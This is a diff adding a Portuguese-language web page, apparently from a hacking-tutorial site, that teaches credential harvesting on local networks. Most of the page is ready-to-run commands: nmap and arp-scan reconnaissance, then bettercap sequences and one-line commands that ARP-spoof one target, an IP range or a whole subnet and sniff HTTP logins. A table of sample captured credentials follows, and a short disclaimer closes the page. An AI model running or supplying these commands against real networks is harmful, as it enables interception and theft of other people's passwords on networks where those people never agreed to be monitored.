@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Credential Harvesting - Portal Hackers Brasil</title>
+    <link rel="stylesheet" href="../../../../../componentes/estilo-global.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+</head>
+<body>
+ <header class="header-container">
+    <img src="../../../../../images/Portal.jpg" class="logo">
+    <h1>Credential Harvesting - Captura de Credenciais</h1>
+
+     <nav>
+        <a href="../../../../../index.html">Início</a> 
+        <a href="comandos.html">Comandos</a> 
+        <a href="scripts.html">Scripts</a> 
+    </nav>
+</header>
+
+<div class="container">
+
+    <section class="introducao">
+       <p>Credential Harvesting é uma técnica de ataque Man-in-the-Middle (MITM) que intercepta e captura credenciais de autenticação em tráfego HTTP. Esta técnica explora a falta de criptografia em comunicações HTTP para capturar usuários, senhas e outras informações sensíveis transmitidas através de formulários de login. É uma demonstração poderosa da importância de utilizar HTTPS em todas as aplicações web.</p>
+    </section>  
+
+    <section class="alias">
+       <h2>Fase 1: Explorar a Rede</h2>
+         <p>Identifique os dispositivos na rede local antes do ataque:</p>
+           <ul class="commands">
+              <li><pre><code><strong>ip addr show</strong></code> - Ver interface de rede e IP local</pre></li>
+              <li><pre><code><strong>ip route | grep default</strong></code> - Descobrir gateway da rede</pre></li>
+              <li><pre><code><strong>nmap -sn 192.168.0.0/24</strong></code> - Escanear dispositivos ativos</pre></li>
+              <li><pre><code><strong>arp-scan --interface=wlan0 --localnet</strong></code> - Alternativa para descobrir hosts</pre></li>
+           </ul>
+    </section>
+
+    <section class="alias">
+       <h2>Tutorial: Alvo Único</h2>
+         <p>Para atacar um único dispositivo específico:</p>
+           <ul class="commands">
+              <li><pre><code><strong>bettercap -iface wlan0</strong></code> - Iniciar Bettercap na interface WiFi</pre></li>
+              <li><pre><code><strong>net.probe on</strong></code> - Ativar descoberta de hosts</pre></li>
+              <li><pre><code><strong>net.recon on</strong></code> - Ativar reconhecimento de rede</pre></li>
+              <li><pre><code><strong>net.show</strong></code> - Ver hosts encontrados</pre></li>
+              <li><pre><code><strong>set arp.spoof.targets 192.168.0.10</strong></code> - Definir alvo único</pre></li>
+              <li><pre><code><strong>arp.spoof on</strong></code> - Iniciar ARP spoofing</pre></li>
+              <li><pre><code><strong>set net.sniff.verbose true</strong></code> - Sniffer detalhado</pre></li>
+              <li><pre><code><strong>set net.sniff.local true</strong></code> - Capturar tráfego local</pre></li>
+              <li><pre><code><strong>net.sniff on</strong></code> - Iniciar captura de credenciais</pre></li>
+           </ul>
+    </section>
+
+    <section class="alias">
+       <h2>Comando Completo - Alvo Único</h2>
+         <p>Execute tudo em um único comando:</p>
+           <ul class="commands">
+              <li><pre><code><strong>bettercap -iface wlan0 -eval "net.probe on; net.recon on; set arp.spoof.targets 192.168.0.10; arp.spoof on; set net.sniff.verbose true; set net.sniff.local true; net.sniff on"</strong></code> - Comando automatizado para alvo único</pre></li>
+           </ul>
+    </section>
+
+    <section class="alias">
+       <h2>Tutorial: Múltiplos Alvos</h2>
+         <p>Para atacar vários dispositivos simultaneamente:</p>
+           <ul class="commands">
+              <li><pre><code><strong>set arp.spoof.targets 192.168.0.10,192.168.0.12,192.168.0.14</strong></code> - Lista de IPs separados por vírgula</pre></li>
+              <li><pre><code><strong>set arp.spoof.targets 192.168.0.10-20</strong></code> - Range de IPs</pre></li>
+              <li><pre><code><strong>set arp.spoof.targets 192.168.0.0/24</strong></code> - Toda a subnet (cuidado!)</pre></li>
+              <li><pre><code><strong>set arp.spoof.whitelist 192.168.0.1,192.168.0.18</strong></code> - Excluir gateway e seu IP</pre></li>
+           </ul>
+    </section>
+
+    <section class="alias">
+       <h2>Comando Completo - Múltiplos Alvos</h2>
+         <p>Para atacar vários dispositivos de uma vez:</p>
+           <ul class="commands">
+              <li><pre><code><strong>bettercap -iface wlan0 -eval "net.probe on; net.recon on; set arp.spoof.targets 192.168.0.10,192.168.0.12,192.168.0.14; arp.spoof on; net.sniff on"</strong></code> - 3 alvos específicos</pre></li>
+              <li><pre><code><strong>bettercap -iface wlan0 -eval "net.probe on; net.recon on; set arp.spoof.targets 192.168.0.10-20; arp.spoof on; net.sniff on"</strong></code> - Range de IPs</pre></li>
+              <li><pre><code><strong>bettercap -iface wlan0 -eval "net.probe on; net.recon on; set arp.spoof.targets 192.168.0.2-254; set arp.spoof.whitelist 192.168.0.1,192.168.0.18; arp.spoof on; net.sniff on"</strong></code> - Todos exceto gateway e seu IP</pre></li>
+           </ul>
+    </section>
+
+    <section class="alias">
+       <h2>Monitoramento e Captura</h2>
+         <p>Comandos úteis durante a captura:</p>
+           <ul class="commands">
+              <li><pre><code><strong>net.show</strong></code> - Ver estatísticas da rede</pre></li>
+              <li><pre><code><strong>net.sessions</strong></code> - Ver sessões ativas</pre></li>
+              <li><pre><code><strong>arp.spoof off</strong></code> - Parar ARP spoofing</pre></li>
+              <li><pre><code><strong>net.sniff off</strong></code> - Parar sniffer</pre></li>
+              <li><pre><code><strong>quit</strong></code> - Sair do Bettercap</pre></li>
+           </ul>
+    </section>
+
+    <section class="tables">
+       <h2>Exemplo de Credenciais Capturadas</h2>
+       <table>
+          <thead>
+              <tr>
+                  <th>Campo</th>
+                  <th>Valor Capturado</th>
+              </tr>
+          </thead>
+          <tbody>
+              <tr>
+                  <td>Usuário</td>
+                  <td>Bruno82</td>
+              </tr>
+              <tr>
+                  <td>Senha</td>
+                  <td>@Bruno82</td>
+              </tr>
+              <tr>
+                  <td>Protocolo</td>
+                  <td>HTTP</td>
+              </tr>
+              <tr>
+                  <td>Alvo</td>
+                  <td>192.168.0.11</td>
+              </tr>
+          </tbody>
+       </table>
+    </section>
+
+    <section class="alias">
+       <h2>Considerações de Segurança</h2>
+         <p>⚠️ Use com responsabilidade:</p>
+           <ul class="commands">
+              <li><pre><code><strong>Apenas redes próprias</strong></code> - Nunca em redes sem autorização</pre></li>
+              <li><pre><code><strong>Para fins educacionais</strong></code> - Aprenda para proteger, não para atacar</pre></li>
+              <li><pre><code><strong>Testes autorizados</strong></code> - Somente com permissão explícita</pre></li>
+              <li><pre><code><strong>Use HTTPS</strong></code> - Proteja seus próprios sites com SSL/TLS</pre></li>
+           </ul>
+    </section>
+
+</div>
+
+ <footer>
+    <p>&copy; 2025 - Portal Hackers Brasil | Todos os direitos reservados</p>
+    <div class="redes-sociais">
+      <a href="#" target="_blank"><i class="fab fa-youtube"></i></a>
+      <a href="#" target="_blank"><i class="fab fa-instagram"></i></a>
+    </div>
+  </footer>
+
+</body>
+</html>
